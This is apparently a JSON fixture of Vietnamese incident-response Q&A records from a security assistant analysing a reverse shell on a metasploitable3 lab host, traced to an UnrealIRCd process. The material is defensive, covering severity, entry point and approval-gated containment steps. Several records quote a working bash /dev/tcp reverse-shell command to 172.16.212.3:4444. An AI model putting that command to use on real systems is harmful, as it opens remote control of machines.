@@ -1,0 +1,5324 @@
+[
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Sự cố này là gì?",
+  "total_s": 1.38,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.what"
+  ],
+  "conclusion": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa. Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.what"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ],
+    "pid": [
+     "2819"
+    ]
+   },
+   "question": "Sự cố này là gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa. Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện. Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.what"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    },
+    {
+     "fact_id": "F8",
+     "certainty": "OBSERVED",
+     "statement": "Thời gian hoạt động: từ 02:16:24 đến 10:40:36 UTC ngày 24/12/2026.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Máy bị mở kênh điều khiển từ xa (reverse shell) — trên máy metasploitable3-ub1404. Một tiến trình trên máy đã tự kết nối ra ngoài và trao quyền gõ lệnh cho bên kia — dấu hiệu máy đang bị điều khiển từ xa.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "text": "Cụ thể: tiến trình sh (PID 2819) trên máy đang giữ một kết nối ra ngoài tới 172.16.212.3:4444, và ô nhập/xuất lệnh của nó được nối thẳng vào kết nối này — bên kia gõ lệnh là máy thực hiện.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ],
+      "pid": [
+       "2819"
+      ]
+     },
+     "fact_ids": [
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "N1"
+     ]
+    },
+    {
+     "text": "Phát hiện lúc 09:16 ngày 24/12; lần gần nhất còn thấy là 17:40 ngày 24/12.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F8"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Nó nguy hiểm cỡ nào?",
+  "total_s": 1.05,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.severity"
+  ],
+  "conclusion": "Mức Cao — điểm rủi ro 74/100. Vì: bên ngoài có thể gõ lệnh tuỳ ý trên máy này từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập. Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.severity"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Nó nguy hiểm cỡ nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Mức Cao — điểm rủi ro 74/100. Vì: bên ngoài có thể gõ lệnh tuỳ ý trên máy này từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập. Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.severity"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Mức Cao — điểm rủi ro 74/100. Vì: bên ngoài có thể gõ lệnh tuỳ ý trên máy này từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1",
+      "F7"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9",
+      "N1"
+     ]
+    },
+    {
+     "text": "Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Kẻ tấn công vào bằng đường nào?",
+  "total_s": 1.46,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.entry"
+  ],
+  "conclusion": "Chuỗi tiến trình ghi nhận trên máy: ircd (PID 1695) → sh (PID 2817) → bash (PID 2818) → sh (PID 2819). Các shell này do dịch vụ ircd (/opt/unrealircd/Unreal3.2/src/ircd) sinh ra, nên nhiều khả năng kẻ tấn công đi vào qua chính dịch vụ đó. Đây là suy luận từ quan hệ cha–con của tiến trình; sự cố không lưu gói tin của lượt khai thác. Máy nhận kết nối điều khiển ở phía bên kia: 172.16.212.3:4444.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.entry"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ],
+    "pid": [
+     "1695",
+     "2817",
+     "2818",
+     "2819"
+    ]
+   },
+   "question": "Kẻ tấn công vào bằng đường nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Chuỗi tiến trình ghi nhận trên máy: ircd (PID 1695) → sh (PID 2817) → bash (PID 2818) → sh (PID 2819). Các shell này do dịch vụ ircd (/opt/unrealircd/Unreal3.2/src/ircd) sinh ra, nên nhiều khả năng kẻ tấn công đi vào qua chính dịch vụ đó. Đây là suy luận từ quan hệ cha–con của tiến trình; sự cố không lưu gói tin của lượt khai thác. Máy nhận kết nối điều khiển ở phía bên kia: 172.16.212.3:4444.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.entry"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Chuỗi tiến trình ghi nhận trên máy: ircd (PID 1695) → sh (PID 2817) → bash (PID 2818) → sh (PID 2819).",
+     "intent": "plain.entry",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "pid": [
+       "1695",
+       "2817",
+       "2818",
+       "2819"
+      ]
+     },
+     "fact_ids": [
+      "F6"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "text": "Các shell này do dịch vụ ircd (/opt/unrealircd/Unreal3.2/src/ircd) sinh ra, nên nhiều khả năng kẻ tấn công đi vào qua chính dịch vụ đó. Đây là suy luận từ quan hệ cha–con của tiến trình; sự cố không lưu gói tin của lượt khai thác.",
+     "intent": "plain.entry",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F6"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "text": "Máy nhận kết nối điều khiển ở phía bên kia: 172.16.212.3:4444.",
+     "intent": "plain.entry",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ]
+     },
+     "fact_ids": [
+      "F7"
+     ],
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Giờ tôi nên làm gì?",
+  "total_s": 1.05,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.next_steps"
+  ],
+  "conclusion": "Nên làm theo thứ tự: 1) Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404. 2) Thu bằng chứng tiến trình sh (PID 2817) trước, rồi dừng cây tiến trình bắt đầu từ nó. 3) Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong. 4) Sau khi đã cắt: dừng hoặc cập nhật dịch vụ ircd — nơi shell được sinh ra — trước khi mở lại. Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+  "recommendations": [
+   {
+    "text": "Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404.",
+    "requires_approval": true
+   },
+   {
+    "text": "Thu bằng chứng tiến trình sh (PID 2817) trước, rồi dừng cây tiến trình bắt đầu từ nó.",
+    "requires_approval": true
+   },
+   {
+    "text": "Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong.",
+    "requires_approval": true
+   },
+   {
+    "text": "Sau khi đã cắt: dừng hoặc cập nhật dịch vụ ircd — nơi shell được sinh ra — trước khi mở lại.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.next_steps"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Giờ tôi nên làm gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Nên làm theo thứ tự: 1) Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404. 2) Thu bằng chứng tiến trình sh (PID 2817) trước, rồi dừng cây tiến trình bắt đầu từ nó. 3) Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong. 4) Sau khi đã cắt: dừng hoặc cập nhật dịch vụ ircd — nơi shell được sinh ra — trước khi mở lại. Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.next_steps"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404.",
+     "requires_approval": true
+    },
+    {
+     "text": "Thu bằng chứng tiến trình sh (PID 2817) trước, rồi dừng cây tiến trình bắt đầu từ nó.",
+     "requires_approval": true
+    },
+    {
+     "text": "Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong.",
+     "requires_approval": true
+    },
+    {
+     "text": "Sau khi đã cắt: dừng hoặc cập nhật dịch vụ ircd — nơi shell được sinh ra — trước khi mở lại.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Nên làm theo thứ tự: 1) Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404. 2) Thu bằng chứng tiến trình sh (PID 2817) trước, rồi dừng cây tiến trình bắt đầu từ nó. 3) Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong. 4) Sau khi đã cắt: dừng hoặc cập nhật dịch vụ ircd — nơi shell được sinh ra — trước khi mở lại.",
+     "steps": [
+      "Chặn địa chỉ 172.16.212.3 để cắt liên lạc của kẻ tấn công với máy metasploitable3-ub1404.",
+      "Thu bằng chứng tiến trình sh (PID 2817) trước, rồi dừng cây tiến trình bắt đầu từ nó.",
+      "Nếu chưa chắc đã cắt hết, cô lập máy metasploitable3-ub1404 khỏi mạng cho tới khi kiểm tra xong.",
+      "Sau khi đã cắt: dừng hoặc cập nhật dịch vụ ircd — nơi shell được sinh ra — trước khi mở lại."
+     ],
+     "intent": "plain.next_steps",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F6",
+      "F7",
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "N1"
+     ]
+    },
+    {
+     "hint": "where_to_act",
+     "text": "Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+     "intent": "plain.next_steps",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Chặn nó lại giúp tôi.",
+  "total_s": 1.03,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "action_request"
+  ],
+  "conclusion": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Địa chỉ liên quan trong sự cố này: 172.16.212.3. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "action_request"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ]
+   },
+   "question": "Chặn nó lại giúp tôi.",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Địa chỉ liên quan trong sự cố này: 172.16.212.3. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "action.request"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Địa chỉ liên quan trong sự cố này: 172.16.212.3. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+     "intent": "action.request",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ]
+     },
+     "fact_ids": [
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
